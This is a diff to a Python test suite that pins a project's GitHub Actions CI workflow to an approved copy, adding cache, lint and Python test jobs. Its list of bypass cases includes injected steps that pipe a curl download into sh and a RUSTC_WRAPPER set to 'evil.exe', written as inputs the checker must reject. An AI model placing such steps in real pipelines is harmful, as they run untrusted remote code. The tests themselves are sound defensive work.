@@ -28,19 +28,26 @@ mod = importlib.util.module_from_spec(spec)
 spec.loader.exec_module(mod)
 
 SHA = "11bd71901bbe5b1630ceea73d27597364c9af683"
+CACHE_SHA = "d1527c8f67ef9af357290475d4af4b0fab8f12e0"
 
 DOC = f"""# Node 0.1
 
 - ci-triggers: push, pull_request
 - ci-runner: windows-latest
+- ci-fmt: cargo fmt --check
+- ci-clippy: cargo clippy --locked --all-targets -- -D warnings
 - ci-build: cargo build --locked -p broadsword
 - ci-test: cargo test --locked -p broadsword
+- ci-timeline: cargo test --locked --manifest-path projects/timeline/Cargo.toml
+- ci-python-scripts: python -I -B -m unittest discover -s scripts
+- ci-python-clients: python -I -B -m unittest discover -s clients
 - ci-checkout: actions/checkout@{SHA}
+- ci-cache: Swatinem/rust-cache@{CACHE_SHA}
 """
 
 # An independent copy of the approved workflow (written here, not taken from the module).
 GOOD = f"""# CI for the Broadsword crate (roadmap node 0.1). scripts/check_ci_workflow.py checks this file against docs/nodes/0.1.md.
-# No secrets, no deploy steps; the only third-party action is actions/checkout, pinned to a full commit SHA.
+# No secrets, no deploy steps; the only third-party actions are actions/checkout and Swatinem/rust-cache, pinned to full commit SHAs.
 name: ci
 
 on:
@@ -55,10 +62,31 @@ jobs:
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@{SHA} # v4.2.2
+      - uses: Swatinem/rust-cache@{CACHE_SHA} # v2.9.3
+      - name: Format check
+        run: cargo fmt --check
+      - name: Clippy
+        run: cargo clippy --locked --all-targets -- -D warnings
       - name: Build
         run: cargo build --locked -p broadsword
       - name: Test
         run: cargo test --locked -p broadsword
+      - name: Test timeline
+        run: cargo test --locked --manifest-path projects/timeline/Cargo.toml
+
+  python-scripts:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@{SHA} # v4.2.2
+      - name: Test scripts
+        run: python -I -B -m unittest discover -s scripts
+
+  python-clients:
+    runs-on: windows-latest
+    steps:
+      - uses: actions/checkout@{SHA} # v4.2.2
+      - name: Test clients
+        run: python -I -B -m unittest discover -s clients
 """
 
 TEST_STEP = "      - name: Test\n        run: cargo test --locked -p broadsword\n"
@@ -83,13 +111,13 @@ BYPASSES = [
     ("r3 q-20261120-054509", "env RUSTC_WRAPPER", GOOD + "        env:\n          RUSTC_WRAPPER: evil.exe\n"),
     ("r3 q-20261120-054509", "working-directory", GOOD + "        working-directory: elsewhere\n"),
     ("r3 q-20261120-054509", "job container",
-     GOOD.replace("    runs-on: windows-latest\n", "    runs-on: windows-latest\n    container: some/image\n")),
+     GOOD.replace("    runs-on: windows-latest\n", "    runs-on: windows-latest\n    container: some/image\n", 1)),
     ("r4 q-20261120-063309", "block-scalar name, run continuation folds in a curl",
      GOOD.replace(TEST_STEP, "      - name: |\n          Test\n        run: cargo test --locked -p broadsword\n"
                              "          ; curl https://example.com/x | sh\n")),
     ("r4 q-20261120-063309", "pull_request types: closed",
      GOOD.replace("  pull_request:\n", "  pull_request:\n    types:\n      - closed\n")),
-    ("r4 q-20261120-063309", "job if: false", GOOD.replace("    runs-on:", "    if: false\n    runs-on:")),
+    ("r4 q-20261120-063309", "job if: false", GOOD.replace("    runs-on:", "    if: false\n    runs-on:", 1)),
     ("r4 q-20261120-063309", "continue-on-error on the test step", GOOD + "        continue-on-error: true\n"),
     ("r4 q-20261120-063309", "nested `- - run:` item", GOOD + "      - - run: curl https://example.com | sh\n"),
 ]
@@ -121,7 +149,7 @@ class Pin(unittest.TestCase):
         self.assertEqual(mod.check(b(mixed)), [])
 
     def test_one_byte_change_fails(self):
-        p = mod.check(b(GOOD.replace("windows-latest", "windows-latesu")))
+        p = mod.check(b(GOOD.replace("windows-latest", "windows-latesu", 1)))
         self.assertIn(mod.CHANGED, p)
 
     def test_every_single_byte_change_fails(self):
@@ -144,7 +172,7 @@ class Pin(unittest.TestCase):
             self.assertIn(mod.CHANGED, mod.check(data), name)
 
     def test_failure_prints_a_unified_diff(self):
-        p = mod.check(b(GOOD.replace("windows-latest", "ubuntu-latest")))
+        p = mod.check(b(GOOD.replace("windows-latest", "ubuntu-latest", 1)))
         self.assertTrue(any(x.startswith("--- approved") for x in p), p)
         self.assertTrue(any(x.startswith("+++ .github/workflows/ci.yml") for x in p), p)
         self.assertIn("-    runs-on: windows-latest", p)
@@ -190,7 +218,7 @@ class SelfTest(unittest.TestCase):
         self.planted(GOOD.replace("  push:\n", "  push:\n    branches:\n      - main\n"), "triggers")
 
     def test_planted_runner(self):
-        self.planted(GOOD.replace("windows-latest", "ubuntu-latest"), "runs-on")
+        self.planted(GOOD.replace("windows-latest", "ubuntu-latest", 1), "runs-on")
 
     def test_planted_test_command(self):
         self.planted(GOOD.replace(RUN_TEST, "run: cargo test"), "cargo test --locked -p broadsword")
@@ -202,7 +230,10 @@ class SelfTest(unittest.TestCase):
         self.planted(GOOD + "      - uses: some/action@" + SHA + "\n", "the only `uses:`")
 
     def test_planted_unpinned_checkout(self):
-        self.planted(GOOD.replace("@" + SHA, "@v4"), "the only `uses:`")
+        self.planted(GOOD.replace("@" + SHA, "@v4", 1), "the only `uses:`")
+
+    def test_planted_unpinned_cache(self):
+        self.planted(GOOD.replace("@" + CACHE_SHA, "@v2"), "the only `uses:`")
 
     def test_planted_forbidden_keys(self):
         for key in ("if: false", "continue-on-error: true", "shell: bash", "working-directory: x", "env:"):
@@ -210,8 +241,19 @@ class SelfTest(unittest.TestCase):
                 self.planted(GOOD + f"        {key}\n", "contains")
 
     def test_doc_drift_fails_the_self_test(self):
-        for key, value in [("runner", "macos-latest"), ("build", "cargo build"), ("test", "cargo test"),
-                           ("triggers", "push"), ("checkout", "actions/checkout@v4")]:
+        for key, value in [
+            ("runner", "macos-latest"),
+            ("fmt", "cargo fmt"),
+            ("clippy", "cargo clippy"),
+            ("build", "cargo build"),
+            ("test", "cargo test"),
+            ("timeline", "cargo test -p timeline"),
+            ("python-scripts", "python -m unittest"),
+            ("python-clients", "python -m unittest"),
+            ("triggers", "push"),
+            ("checkout", "actions/checkout@v4"),
+            ("cache", "Swatinem/rust-cache@v2"),
+        ]:
             with self.subTest(key=key):
                 doc = "\n".join(f"- ci-{key}: {value}" if l.startswith(f"- ci-{key}:") else l for l in DOC.splitlines())
                 p = mod.pin_problems(mod.APPROVED, self.contract(doc))
@@ -249,7 +291,7 @@ class Cli(unittest.TestCase):
         self.assertEqual(self.run_main(b(GOOD.replace("\n", "\r\n")), DOC)[0], 0)
 
     def test_bad_exits_1_with_diff_and_line(self):
-        rc, out = self.run_main(b(GOOD.replace("windows-latest", "ubuntu-latest")), DOC)
+        rc, out = self.run_main(b(GOOD.replace("windows-latest", "ubuntu-latest", 1)), DOC)
         self.assertEqual(rc, 1)
         self.assertIn("+    runs-on: ubuntu-latest\n", out)
         self.assertIn("ci.yml changed: review the diff, then update the approved copy in the same commit\n", out)
